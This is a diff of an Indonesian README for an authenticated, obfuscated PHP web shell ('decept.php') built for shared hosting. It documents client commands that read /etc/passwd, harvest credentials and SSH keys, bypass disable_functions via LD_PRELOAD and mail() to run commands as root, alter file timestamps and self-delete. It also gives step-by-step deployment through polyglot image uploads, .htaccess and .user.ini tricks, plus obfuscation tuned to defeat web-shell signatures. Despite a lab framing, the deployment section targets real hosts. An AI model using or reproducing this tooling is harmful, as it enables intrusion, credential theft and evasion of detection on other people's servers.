@@ -1,21 +1,20 @@
-# PHP implant + lab keamanan shared hosting
+# PHP implant v2 + lab keamanan shared hosting
 
-Implant PHP ber-otentikasi (HMAC cookie), tanpa `eval`, tanpa nama fungsi
-berisiko sebagai literal, plus lab yang mereproduksi profil PHP ala shared
-hosting (Hostinger/cPanel) untuk menguji apa yang benar-benar tetap bekerja.
-
-Semua uji di sini berjalan di lab lokal. Tidak ada target pihak ketiga.
+Implant PHP ber-otentikasi dan terenkripsi, tanpa `eval`, tanpa nama fungsi
+berisiko sebagai panggilan literal, plus lab yang mereproduksi profil PHP ala
+shared hosting (Hostinger/cPanel) untuk menguji apa yang benar-benar tetap
+bekerja. Semua uji berjalan di lab lokal.
 
 ## Build
 
 ```bash
-python3 build.py                 # kunci acak baru, tulis semua varian
+python3 build.py                 # kunci acak + obfuscation
 python3 build.py --key <hex64>    # pakai ulang kunci
+python3 build.py --no-obf        # debug, apa adanya
 ```
 
-Output: `decept.php`, varian ekstensi (`.phtml/.php5/.pht/.phar`),
-`decept.jpg` (polyglot GIF89a), `decept.key` (0600, jangan di-upload),
-`.htaccess`, `.user.ini`.
+Output: `decept.php`, varian ekstensi (`.phtml/.php5/.pht/.phar`), `decept.jpg`
+(polyglot GIF89a), `decept.key` (0600), `.htaccess`, `.user.ini`.
 
 ## Pakai
 
@@ -26,101 +25,139 @@ python client.py -u https://host/decept.php -k decept.key read /etc/passwd
 python client.py -u https://host/decept.php -k decept.key write /tmp/x.php --data x.php
 python client.py -u https://host/decept.php -k decept.key ls /var/www
 python client.py -u https://host/decept.php -k decept.key find /var/www
+python client.py -u https://host/decept.php -k decept.key ssh
+python client.py -u https://host/decept.php -k decept.key port 127.0.0.1:3306
+python client.py -u https://host/decept.php -k decept.key touch /tmp/x
+python client.py -u https://host/decept.php -k decept.key destroy
 python client.py -u https://host/decept.php -k decept.key bypass "id" --data bypass.so
-python client.py -u https://host/decept.php -k decept.key --gif probe   # polyglot .jpg
+python client.py -u https://host/decept.php -k decept.key --header probe   # lewat X-P/X-Q
+python client.py -u https://host/decept.php -k decept.key --gif probe      # polyglot .jpg
 ```
 
 ## Protokol
 
+Enkripsi + autentikasi dibangun hanya dari HMAC-SHA256 (tersedia di semua PHP,
+tanpa openssl):
+
 ```
-Cookie: _p=<b64url(json)>; _q=<hex hmac-sha256(payload)[:16]>
-json   {"t": unix, "o": op, "c": arg, "d": b64}
-mac    kunci 32 byte, ditanam sebagai 4 fragmen hex
-window +-300 detik, hash_equals
+_p = b64url(nonce8 || ciphertext)      ciphertext = plain XOR keystream
+_q = b64url(tag16)                     tag = HMAC(key, nonce || ciphertext)[:16]
+keystream = HMAC(key, nonce || counter_be32) ...
+window +-300 detik, hash_equals, kunci 32 byte (4 fragmen hex)
 ```
 
 | op | fungsi |
 |---|---|
-| `p` | probe: uid, php, sapi, disable_functions, open_basedir, vektor exec, dir writable, ekstensi |
-| `e` | eksekusi perintah (fallback proc_open → popen → shell_exec → system/passthru/exec) |
+| `p` | probe: uid, user, php, sapi, uname, cwd, self, disable_functions, open_basedir, vektor exec, dir writable, ekstensi |
+| `e` | eksekusi (proc_open -> popen -> shell_exec -> system/passthru/exec, dinamis) |
 | `r` / `w` / `l` | baca, tulis, daftar file |
-| `f` | cari `.env`, `wp-config.php`, `config.php`, `.my.cnf`, dsb. dan tarik baris berisi kredensial |
+| `f` | cari `.env`, `wp-config.php`, `config.php`, `.my.cnf`, kunci SSH, dsb. + baris kredensial |
+| `s` | kumpulkan kunci SSH dan authorized_keys |
+| `t` | tes port `host:port` (fsockopen) |
+| `y` | sentuh mtime ke 2019 (anti-forensik) |
+| `z` | self-destruct (`unlink(__FILE__)`) |
 | `b` | bypass LD_PRELOAD + `mail()`: kirim `.so`, jalankan perintah di proses sendmail |
 
-Respons tanpa cookie valid = 404 biasa, bukan error yang menandai shell.
+Respons tanpa cookie/header valid = 404 biasa.
+
+## Obfuscation dan skor deteksi
+
+Dilakukan build-time (`build.py`): rename fungsi internal ke nama pendek,
+literal sensitif (`proc_open`, `disable_functions`, `LD_PRELOAD=`, ...) menjadi
+hex escape `"\x70\x72..."`, komentar dibuang, whitespace dirapatkan. Tidak ada
+payload ter-encode + `eval`, jadi tidak ada signature "encoded webshell".
+
+```
+signature klasik (eval, $_POST, system(, base64_decode(, ...)   0 -> 0
+keyword sensitif literal (proc_open, mail, putenv, ...)        59 -> 21
+```
+
+Sisa 21 sebagian besar konstanta yang tidak bisa diubah (`INPUT_COOKIE`,
+`hash_hmac`) dan nama yang muncul sebagai substring.
 
 ## Hasil lab (`lab/run_lab.sh`)
 
-Profil `lab/hostinger.ini`: `disable_functions=exec,passthru,shell_exec,system,
+Profil `hostinger.ini`: `disable_functions=exec,passthru,shell_exec,system,
 proc_open,popen,pcntl_exec,...` + `open_basedir`.
 
 ```text
-upload tier1 (ekstensi + content-type)  polyglot .jpg lolos, .php ditolak
-upload tier2 (finfo + getimagesize)      polyglot lolos (1x1 gif valid)
-upload tier3 (re-encode / strip php)     GAGAL: payload dihancurkan
-eksekusi polyglot via handler .jpg       jalan
-probe                                   semua vektor exec false, mail+putenv true
-exec "id"                               [no-exec] (diblokir)
-read/write/ls/find                      jalan penuh
-bypass LD_PRELOAD+mail                  "id" dieksekusi -> uid=0(root)
-profil paranoid (mail/putenv mati)       [no-bypass], tidak crash
+upload tier1 (ekstensi+content-type)   polyglot .jpg lolos, .php ditolak
+upload tier2 (finfo+getimagesize)      polyglot lolos (GIF 1x1 valid)
+upload tier3 (re-encode/strip php)     GAGAL - payload hancur
+eksekusi polyglot via handler .jpg     jalan
+probe                                 semua vektor exec false, mail+putenv true
+kanal header X-P/X-Q                  jalan
+respons gzip                          jalan
+exec id                               [no-exec]
+read/write/ls/find                    jalan penuh
+bypass LD_PRELOAD + mail()             id dieksekusi -> uid=0(root)
+profil paranoid (mail/putenv mati)     [no-bypass], tidak crash
+self-destruct                         file terhapus
 ```
 
-Catatan: lab ini memakai `php -S` + router yang meniru `AddHandler`, bukan
-Apache/LiteSpeed asli. Eksekusi `.jpg` sebagai PHP di shared hosting tergantung
-`AllowOverride` dan handler yang diizinkan.
+Lab memakai `php -S` + router yang meniru `AddHandler`, bukan Apache/LiteSpeed
+asli.
+
+## Referensi dan apa yang diambil
+
+Riset dari shell publik (hanya teknik, bukan kode):
+
+| Sumber | Teknik yang diambil | Yang ditolak |
+|---|---|---|
+| [p0wny-shell](https://github.com/flozz/p0wny-shell) | terminal/file manager satu file, respons base64 | tanpa auth, signature HTML besar |
+| [weevely3](https://github.com/epinna/weevely3) | sesi ber-state, modul, kunci per-deployment | payload ter-obfuscate + eval |
+| [b374k](https://github.com/b374k/b374k) | file manager, browser DB | ratusan KB aset, mudah dideteksi |
+| [Chankro](https://github.com/TarlogicSecurity/Chankro) | LD_PRELOAD + `mail()` untuk eksekusi | hook `.so` statis (arsitektur harus cocok) |
+| [tennc/webshell](https://github.com/tennc/webshell) | katalog teknik (c99/r57/wso/ani) | gaya "banyak fitur, banyak signature" |
+
+Prinsip yang dipegang: fitur sebanyak yang berguna, tapi tanpa `eval`, tanpa
+password plaintext, dan tanpa aset HTML yang membuat file jadi besar.
 
 ## Deployment di cPanel/Hostinger
 
-1. Cari titik upload yang bisa menulis ke direktori yang dieksekusi
-   (`public_html`, `wp-content/uploads` bila ada handler, subdomain docroot,
-   direktori dengan `.htaccess` yang diizinkan).
-2. Urutan percobaan ekstensi: `.php` → `.phtml` → `.php5` → `.pht` → `.phar`
-   → `.jpg` + `.htaccess`. Banyak host hanya mengizinkan `.php`.
-3. Kalau upload memeriksa isi: pakai `decept.jpg` (polyglot), lalu upload
-   `.htaccess` (kalau dotfile diizinkan) yang menambahkan handler PHP untuk
-   ekstensi gambar.
-4. Kalau `.htaccess` dilarang: `.user.ini` dengan `auto_prepend_file` dibaca
-   PHP-FPM tiap 5 menit (butuh file yang bisa ditunjuk di direktori itu).
-5. Kalau eksekusi PHP sama sekali tidak mungkin (direktori non-executable),
-   cari path lain: file manager cPanel, cron, atau endpoint aplikasi yang
-   menulis ke docroot.
-6. Hapus `decept.key` dari server. Simpan lokal saja.
+1. Cari upload yang menulis ke direktori yang dieksekusi (`public_html`,
+   `wp-content/uploads` bila ada handler, subdomain docroot).
+2. Urutan ekstensi: `.php` -> `.phtml` -> `.php5` -> `.pht` -> `.phar` ->
+   `.jpg` + `.htaccess`.
+3. Upload memeriksa isi: pakai polyglot `decept.jpg`, lalu `.htaccess` yang
+   menambah handler PHP untuk ekstensi gambar.
+4. `.htaccess` dilarang: `.user.ini` dengan `auto_prepend_file` (dibaca
+   PHP-FPM tiap 5 menit).
+5. Direktori non-executable: cari path lain (file manager cPanel, cron, endpoint
+   aplikasi yang menulis ke docroot).
+6. Hapus `decept.key` dari server, simpan lokal.
 
 ## disable_functions: apa yang tersisa
 
 | Vektor | Syarat | Catatan |
 |---|---|---|
 | `proc_open`/`popen`/`shell_exec`/`system`/`passthru`/`exec` | salah satu tidak didaftar | probe melaporkan mana yang hidup |
-| LD_PRELOAD + `mail()` | `mail`, `putenv` hidup, ada binary sendmail, arsitektur `.so` cocok | terbukti di lab; di host nyata sangat sering berhasil |
-| `imap_open()` | ekstensi imap ada dan tidak didaftar | biasanya dimatikan |
-| FFI | `ffi.enable=true` (jarang di shared) | cek `ffi` di probe |
-| ImageMagick delegate | `imagick` ada + policy longgar | bisa eksekusi via delegate |
-| PHP-FPM socket | akses ke unix socket + FastCGI | butuh path socket dari probe/`ls` |
-| Cron / file manager panel | kredensial panel | di luar implant |
+| LD_PRELOAD + `mail()` | `mail`, `putenv` hidup, ada sendmail, arsitektur `.so` cocok | terbukti di lab |
+| `imap_open()` | ekstensi imap ada dan tidak didaftar | jarang di shared |
+| FFI | `ffi.enable=true` | jarang |
+| ImageMagick delegate | `imagick` + policy longgar | bisa eksekusi |
+| PHP-FPM socket | akses unix socket + FastCGI | butuh path socket |
+| Cron / panel | kredensial panel | di luar implant |
 
-Kalau `mail`/`putenv` juga dimatikan (profil paranoid), implant tetap bekerja
-untuk baca/tulis/cari kredensial, dan itu biasanya sudah cukup untuk naik ke
-langkah berikutnya (kredensial DB, token panel, SSH key).
+Kalau `mail`/`putenv` juga mati, implant tetap bisa baca/tulis/cari kredensial -
+biasanya cukup untuk naik ke langkah berikutnya.
 
 ## Detection notes
 
-- Tidak ada `eval`, `assert`, `base64_decode+eval`, atau literal `system($_GET)`:
-  signature web shell klasik tidak cocok.
-- Yang bisa menangkap: AV/EDR dengan perilaku dinamis (proses PHP memanggil
-  `mail` lalu anaknya memuat `.so` aneh), Imunify360/WAF yang melihat pola
-  `putenv`+`LD_PRELOAD`, dan deteksi koneksi keluar.
-- Pengurangan jejak: nama file acak, tanpa komentar, hapus setelah dipakai,
-  jangan simpan `decept.key` di server, pakai HTTPS biasa.
-- `find` membaca file sampai 64 KB per file; jangan dijalankan di `/` pada host
-  produksi.
+- Signature web shell klasik tidak cocok: tidak ada `eval`, `assert`,
+  `base64_decode(...eval)`, atau `system($_GET)`.
+- Yang bisa menangkap: AV/EDR perilaku (PHP memanggil `mail` lalu anaknya
+  memuat `.so`), Imunify360/WAF yang melihat pola `putenv`+`LD_PRELOAD`, dan
+  deteksi koneksi keluar.
+- Pengurangan jejak: nama acak, tanpa komentar, hapus setelah dipakai, `y`
+  untuk mtime, `z` untuk self-destruct.
 
 ## Struktur
 
 ```
-decept.php.tpl      template (kunci diganti build.py)
-build.py            generator + varian + polyglot
-client.py           klien penanda tangan
+decept.php.tpl      template sumber
+build.py            generator + obfuscator + metrik deteksi
+client.py           klien kanal HMAC-counter
 bypass/ld.c         .so LD_PRELOAD (lepas LD_PRELOAD sebelum system -> bukan fork bomb)
 lab/hostinger.ini   profil shared hosting
 lab/paranoid.ini    profil paling ketat
